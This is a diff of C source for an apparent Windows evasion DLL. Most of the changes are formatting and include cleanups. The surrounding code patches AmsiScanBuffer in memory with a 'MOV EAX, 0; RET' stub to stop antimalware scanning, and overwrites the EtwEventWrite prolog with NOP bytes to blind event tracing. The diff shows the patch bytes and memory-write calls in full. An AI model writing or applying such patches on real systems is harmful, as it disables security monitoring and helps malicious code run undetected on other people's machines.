@@ -1,8 +1,7 @@
 #define WIN32_LEAN_AND_MEAN
-#include <Windows.h>
+#include <windows.h>
 #include <winternl.h>
-#include <Psapi.h>
-#include <amsize.h>
+#include <psapi.h>
 #include <string.h>
 #include <unhook.h>
 
@@ -17,7 +16,10 @@ static BOOL g_bEtwUnhooked = FALSE;
 BOOL IsWow64() {
     BOOL bIsWow64 = FALSE;
     typedef BOOL (WINAPI *fnIsWow64Process)(HANDLE, PBOOL);
-    fnIsWow64Process fn = (fnIsWow64Process)GetProcAddress(GetModuleHandleW(L"kernel32.dll"), "IsWow64Process");
+    fnIsWow64Process fn = (fnIsWow64Process)GetProcAddress(
+        GetModuleHandleW(L"kernel32.dll"), 
+        "IsWow64Process"
+    );
     if (fn) { fn(GetCurrentProcess(), &bIsWow64); }
     return bIsWow64;
 }
@@ -48,11 +50,9 @@ __declspec(dllexport) void WINAPI UnhookAmsi() {
     FARPROC pAmsiScanBuffer = GetProcAddress(hamsi, "AmsiScanBuffer");
     if (!pAmsiScanBuffer) { FreeLibrary(hamsi); return; }
 
-    HMODULE hKernel = GetModuleHandleW(L"kernel32.dll");
-    if (!hKernel) { FreeLibrary(hamsi); return; }
-
     // Patch AmsiScanBuffer to return S_OK immediately (no scan)
-    uint8_t stub[] = { 0xB8, 0x00, 0x00, 0x00, 0x00, 0xC3 }; // MOV EAX, 0; RET
+    // MOV EAX, 0; RET = 0xB8 0x00 0x00 0x00 0x00 0xC3
+    uint8_t stub[] = { 0xB8, 0x00, 0x00, 0x00, 0x00, 0xC3 };
 
     WriteMemory((void*)pAmsiScanBuffer, &stub, sizeof(stub));
     MakeExecutable((void*)pAmsiScanBuffer, sizeof(stub));
@@ -81,7 +81,7 @@ __declspec(dllexport) void WINAPI UnhookEtw() {
     }
 
     // NOP the entire function prolog (first 14 bytes)
-    uint8_t nops[14] = { 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 
+    uint8_t nops[14] = { 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90, 0x90,
                           0x90, 0x90, 0x90, 0x90, 0x90, 0x90 };
 
     WriteMemory((void*)pEtwEventWrite, nops, 14);
@@ -143,7 +143,6 @@ __declspec(dllexport) BOOL WINAPI InitializeUnhooks() {
 
 __declspec(dllexport) void WINAPI CleanupUnhooks() {
     // Optionally restore original functions here
-    // For now, we just flag as done
     g_bAmsiUnhooked = FALSE;
     g_bEtwUnhooked = FALSE;
 }
